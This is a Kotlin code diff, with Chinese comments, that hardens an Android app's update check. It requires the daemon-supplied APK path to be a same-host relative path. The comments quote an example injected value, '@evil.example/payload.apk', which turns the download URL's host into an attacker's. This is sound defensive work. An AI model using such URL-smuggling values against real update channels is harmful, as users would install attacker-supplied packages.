@@ -322,7 +322,24 @@ private suspend fun askDaemon(base: String): UpdateResult? {
         // （发布流程出过包名与内容错位）。用户下完装上才发现版本不对——
         // 比"没更新"更糟，因为它让人以为更新成功了。
         val apkVersion = obj["apkVersion"]?.jsonPrimitive?.content.orEmpty()
-        val direct = if (apkReady && apkVersion == version) root + apkPath else null
+        // ⚠️ **apk 必须是本站的相对路径**，不能是任意字符串。
+        //
+        // 它是执行端给的（明文 http，链路上谁都能改），而以前是直接 `root + apkPath`：
+        // 一个 `@evil.example/payload.apk` 就能把整条 URL 变成
+        // `http://<执行端>@evil.example/payload.apk` —— URL 里的 authority 是
+        // **evil.example**，前面那截只是 userinfo。用户看到"来自执行端"的更新提示，
+        // 下载并安装的却是别人的包。
+        //
+        // 只认 `/` 开头、且不含 `@` `?` `#` `//` 的路径：那种拼出来必然落在同一个 host 上。
+        val safePath = apkPath.takeIf {
+            it.startsWith("/") && !it.startsWith("//") &&
+                it.none { c -> c == '@' || c == '?' || c == '#' || c == '\\' || c.isWhitespace() }
+        }
+        val direct = if (apkReady && apkVersion == version && safePath != null) {
+            root + safePath
+        } else {
+            null
+        }
         UpdateResult.Ok(
             latest = version,
             source = "执行端",
